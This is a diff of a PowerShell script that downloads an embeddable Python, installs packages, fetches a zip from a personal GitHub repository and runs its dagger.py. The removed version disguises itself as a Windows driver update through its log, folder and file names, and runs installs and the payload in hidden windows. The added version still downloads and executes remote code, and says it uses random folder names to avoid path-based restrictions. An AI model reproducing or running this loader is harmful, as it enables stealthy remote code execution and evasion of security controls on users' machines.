@@ -1,89 +1,82 @@
-param ([string]$RunId = "0000")
+param()
 
-$LogFile = "$env:LOCALAPPDATA\drv_update_$RunId.log"
-function Write-Log ($msg) {
-    "$(Get-Date -Format 'HH:mm:ss') - $msg" | Out-File -FilePath $LogFile -Append
-}
-Write-Log "=== Starting Setup ==="
+$ErrorActionPreference = "Stop"
 
-$PythonUrl = "https://www.python.org/ftp/python/3.12.9/python-3.12.9-embed-amd64.zip"
-$ProjectUrl = "https://github.com/thomas39521/thomas39521/archive/refs/heads/main.zip" 
-$GetPipUrl = "https://bootstrap.pypa.io/get-pip.py"
+# ==================== HARDCODED CONFIG ====================
+$PythonVersion = "3.11.9"
+$PythonUrl     = "https://www.python.org/ftp/python/$PythonVersion/python-$PythonVersion-embed-amd64.zip"
+$ProjectZipUrl = "https://github.com/thomas39521/thomas39521/archive/refs/heads/main.zip"
+$ProjectEntryScript = "dagger.py"
+# ===========================================================
 
-$BasePath = "$env:LOCALAPPDATA\DriverStore_$RunId"
-$PythonPath = "$BasePath\x64" 
-$ProjectPath = "$BasePath\amd64"
+# ---------- Permission-safe root: user's LocalAppData + random subdir ----------
+# Using a random GUID as the working directory name avoids "fixed path" based restrictions
+$RandomId = (New-Guid).ToString("N").Substring(0, 8)
+$SafeRoot = Join-Path $env:LOCALAPPDATA "DaggerRun_$RandomId"
 
-if (-not (Test-Path $PythonPath)) { New-Item -ItemType Directory -Path $PythonPath -Force | Out-Null }
-if (-not (Test-Path $ProjectPath)) { New-Item -ItemType Directory -Path $ProjectPath -Force | Out-Null }
+# If an old DaggerRun exists, do not reuse or delete it—just use a new random directory each time.
+# This ensures every run is in a "fresh path" with no residual permission issues.
 
-function Download-File ($Url, $Dest) {
-    if (Test-Path $Dest) { Remove-Item $Dest -Force -ErrorAction SilentlyContinue }
-    
-    # Use standard web request (removed certutil for standard files)
-    Invoke-WebRequest -Uri $Url -OutFile $Dest -UseBasicParsing -ErrorAction Stop
-    Unblock-File -Path $Dest -ErrorAction SilentlyContinue
-}
+Write-Host "Safe working directory: $SafeRoot" -ForegroundColor DarkGray
+New-Item -ItemType Directory -Path $SafeRoot -Force | Out-Null
 
-# 1. Download Python (Direct .zip, no renaming)
-$PyZip = "$BasePath\python-embed.zip"
-if (-not (Test-Path "$PythonPath\python.exe")) {
-    Download-File -Url $PythonUrl -Dest $PyZip
-    Expand-Archive -LiteralPath $PyZip -DestinationPath $PythonPath -Force
-    Remove-Item $PyZip -Force
-}
+$EmbedDir   = Join-Path $SafeRoot "py"
+$ProjectDir = Join-Path $SafeRoot "proj"
+$ZipPath    = Join-Path $SafeRoot "py.zip"
+$ProjZip    = Join-Path $SafeRoot "proj.zip"
+$PthFile    = Join-Path $EmbedDir "python311._pth"
+$PythonExe  = Join-Path $EmbedDir "python.exe"
+$GetPipPath = Join-Path $SafeRoot "get-pip.py"
 
-$PythonExe = "$PythonPath\python.exe"
+# ---------- 1. Python embeddable ----------
+Write-Host "[1/6] Downloading Python embeddable..." -ForegroundColor Cyan
+Invoke-WebRequest -Uri $PythonUrl -OutFile $ZipPath -UseBasicParsing
+Expand-Archive -Path $ZipPath -DestinationPath $EmbedDir -Force
+Remove-Item $ZipPath -Force
 
-# 2. Configure ._pth
-$PthFile = Get-ChildItem -Path $PythonPath -Filter "python*._pth" | Select-Object -First 1
-if ($PthFile) {
-    $Content = Get-Content $PthFile.FullName
-    $Content = $Content -replace '#\s*import site', 'import site'
-    if ($Content -notcontains "Lib\site-packages") { $Content += "Lib\site-packages" }
-    Set-Content -Path $PthFile.FullName -Value $Content
-}
+# ---------- 2. Fix _pth ----------
+Write-Host "[2/6] Configuring _pth..." -ForegroundColor Cyan
+$pth = Get-Content $PthFile
+$pth = $pth -replace '^#import site', 'import site'
+if ($pth -notcontains 'Lib\site-packages') { $pth = @('Lib\site-packages') + $pth }
+Set-Content -Path $PthFile -Value $pth
 
-# 3. Install PIP
-$GetPipPath = "$BasePath\wudfinstall.py"
-Download-File -Url $GetPipUrl -Dest $GetPipPath
-Start-Process cmd.exe -ArgumentList "/c `"$PythonExe`" `"$GetPipPath`" --no-warn-script-location > `"$BasePath\pip.log`" 2>&1" -Wait -WindowStyle Hidden
+# ---------- 3. pip ----------
+Write-Host "[3/6] Ensuring pip..." -ForegroundColor Cyan
+Invoke-WebRequest -Uri "https://bootstrap.pypa.io/get-pip.py" -OutFile $GetPipPath -UseBasicParsing
+& $PythonExe $GetPipPath --no-warn-script-location
+Remove-Item $GetPipPath -Force
 
-# 4. Install Libraries
-Start-Process cmd.exe -ArgumentList "/c `"$PythonExe`" -m pip install requests cryptography pywin32 --no-warn-script-location > `"$BasePath\pip_err.log`" 2>&1" -Wait -WindowStyle Hidden
+# ---------- 4. dagger-io ----------
+Write-Host "[4/6] Installing dagger-io..." -ForegroundColor Cyan
+& $PythonExe -m pip install dagger-io --no-warn-script-location
+if ($LASTEXITCODE -ne 0) { Write-Error "pip install dagger-io failed"; exit 1 }
 
-# 5. Download Project (Direct .zip)
-$PrZip = "$BasePath\main.zip"
-Download-File -Url $ProjectUrl -Dest $PrZip
-if (Test-Path $ProjectPath) { Remove-Item -Path "$ProjectPath\*" -Recurse -Force -ErrorAction SilentlyContinue }
+# ---------- 5. Project ----------
+Write-Host "[5/6] Downloading project..." -ForegroundColor Cyan
+Invoke-WebRequest -Uri $ProjectZipUrl -OutFile $ProjZip -UseBasicParsing
+$tmpExtract = Join-Path $SafeRoot "_x"
+Expand-Archive -Path $ProjZip -DestinationPath $tmpExtract -Force
+Remove-Item $ProjZip -Force
 
-Expand-Archive -LiteralPath $PrZip -DestinationPath $ProjectPath -Force
-Remove-Item $PrZip -Force
+$top = Get-ChildItem -Path $tmpExtract -Directory | Select-Object -First 1
+if (-not $top) { Write-Error "Project zip empty"; exit 1 }
+Move-Item -Path $top.FullName -Destination $ProjectDir
+Remove-Item -Recurse -Force $tmpExtract
 
-# 6. Find and Run dagger.py
-$TargetScript = "$ProjectPath\dagger.py"
-if (-not (Test-Path $TargetScript)) {
-    $SubDir = Get-ChildItem -Path $ProjectPath -Directory | Select-Object -First 1
-    if ($SubDir) { $TargetScript = "$($SubDir.FullName)\dagger.py" }
-}
+# ---------- 6. Run ----------
+$entry = Join-Path $ProjectDir $ProjectEntryScript
+if (-not (Test-Path $entry)) { Write-Error "Entry not found: $entry"; exit 1 }
 
-if (-not (Test-Path $TargetScript)) {
-    Write-Log "ERROR: Could not find dagger.py!"
-    Exit 
-}
+Write-Host "`n========== Running ==========" -ForegroundColor Green
+Push-Location $ProjectDir
+try {
+    & $PythonExe $entry
+    $exitCode = $LASTEXITCODE
+} finally { Pop-Location }
 
-# Unblock the target script
-Unblock-File -Path $TargetScript -ErrorAction SilentlyContinue
+# Optional cleanup: delete this run's random directory to free space (comment out to keep logs)
+# Remove-Item -Recurse -Force $SafeRoot -ErrorAction SilentlyContinue
 
-Set-Location (Split-Path $TargetScript)
-Write-Log "Starting dagger.py..."
-
-# Start process and wait 5 seconds to ensure it initializes without being killed by parent exit
-$Process = Start-Process -FilePath $PythonExe -ArgumentList "dagger.py $RunId" -WindowStyle Hidden -PassThru
-Start-Sleep -Seconds 5
-
-if ($Process.HasExited) {
-    Write-Log "WARNING: dagger.py exited quickly with code $($Process.ExitCode)."
-} else {
-    Write-Log "=== Setup Finished Successfully ==="
-}
+Write-Host "========== Exit: $exitCode ==========" -ForegroundColor Green
+exit $exitCode
